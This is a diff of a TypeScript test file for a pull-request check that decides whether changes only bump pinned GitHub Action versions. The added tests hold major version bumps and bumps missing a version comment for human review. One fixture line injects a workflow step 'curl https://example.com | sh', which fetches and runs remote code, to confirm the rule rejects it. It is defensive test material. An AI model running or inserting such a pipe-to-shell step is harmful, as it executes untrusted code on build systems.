@@ -352,6 +352,11 @@ describe('pr_check_rules_advisory: rules that held wrongly are shown and counted
     const more = { ...bump, patch: `${bump.patch}\n+      - run: curl https://example.com | sh` }
     expect(onlyPinnedActionBumps([more])).toBe(false)
     expect(onlyPinnedActionBumps([bump, added('src/x.ts', ['x'])])).toBe(false)
+    // Re-sample (mushi-mushi #1350): a new major version (setup-java v4 to v6) is a change a person looks at.
+    const major = { ...bump, patch: bump.patch.replace('# v3.28.1', '# v4.0.0') }
+    expect(onlyPinnedActionBumps([major])).toBe(false)
+    const noComment = { ...bump, patch: bump.patch.replace(' # v3.28.1', '') }
+    expect(onlyPinnedActionBumps([noComment])).toBe(false)
     expect(evaluatePrCheck({ files: [bump], filesComplete: true, screens: none, policy }).outcome).toBe('hold')
   })
 })
